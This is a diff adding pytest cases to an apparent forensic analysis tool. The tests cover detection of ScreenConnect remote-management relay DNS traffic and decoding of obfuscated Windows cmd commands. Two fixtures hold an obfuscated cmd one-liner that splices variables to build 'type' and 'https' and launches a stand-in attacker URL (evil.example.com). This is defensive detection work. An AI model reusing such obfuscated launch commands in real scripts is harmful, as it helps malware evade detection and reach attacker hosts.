@@ -316,3 +316,45 @@ def test_blockchain_rpc_no_detection_single_host(tmp_path):
     from macdfir_sidecar.network_worker import analyze_blockchain_rpc_resolver_behavior
     dns = [{"timestamp": "2026-01-01T00:00:01Z", "type": "dns_query", "src": "10.0.0.5", "dst": "10.0.0.1", "query": "bsc-testnet.drpc.org"}]
     assert analyze_blockchain_rpc_resolver_behavior([], dns, tmp_path) == []
+
+
+def test_rmm_infrastructure_detection(tmp_path):
+    from macdfir_sidecar.network_worker import analyze_rmm_infrastructure
+    dns = [
+        {"timestamp": "2026-01-01T00:00:01Z", "src": "10.0.0.5", "dst": "10.0.0.1", "query": "instance-abc123-relay.screenconnect.com"},
+        {"timestamp": "2026-01-01T00:00:02Z", "src": "10.0.0.5", "dst": "10.0.0.1", "query": "check.screenconnect.com"},
+    ]
+    rows = analyze_rmm_infrastructure(dns, [], [], tmp_path)
+    assert len(rows) == 1
+    assert rows[0]["severity"] == "high"
+    assert rows[0]["relay_instance_hosts"] == ["instance-abc123-relay.screenconnect.com"]
+    assert "ScreenConnect" in rows[0]["rmm_tools"][0]
+
+
+def test_rmm_benign_dns_noise_filtered(tmp_path):
+    from macdfir_sidecar.network_worker import analyze_rmm_infrastructure
+    assert analyze_rmm_infrastructure([], [], [], tmp_path) == []
+
+
+def test_cmd_variable_splicing_decode(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_cmd_variable_splicing
+    cmd = '(set _a=ty&set _b=pe&set _c=ht&set _d=tP&set _e=s)&(set _t=!_a!!_b!&set _p=!_c!!_d!!_e!)&(!_t! x.log & start !_p!://evil.example.com/x)'
+    rows = analyze_cmd_variable_splicing(tmp_path / "x.bin", cmd.encode(), "x.bin")
+    assert rows
+    assert rows[0]["variable_map"]["_t"] == "type"
+    assert any("evil.example.com" in u for u in rows[0]["urls"])
+    assert rows[0]["severity"] == "high"
+
+
+def test_cmd_variable_splicing_utf16(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_cmd_variable_splicing
+    cmd = '(set _a=ty&set _b=pe&set _c=ht&set _d=tP&set _e=s)&(set _t=!_a!!_b!&set _p=!_c!!_d!!_e!)&(!_t! x.log & start !_p!://evil2.example.com/x)'
+    rows = analyze_cmd_variable_splicing(tmp_path / "x.lnk", cmd.encode("utf-16-le"), "x.lnk")
+    assert rows
+    assert any("evil2.example.com" in u for u in rows[0]["urls"])
+
+
+def test_cmd_variable_splicing_negative(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_cmd_variable_splicing
+    rows = analyze_cmd_variable_splicing(tmp_path / "x.bin", b"plain text with no patterns here", "x.bin")
+    assert rows == []
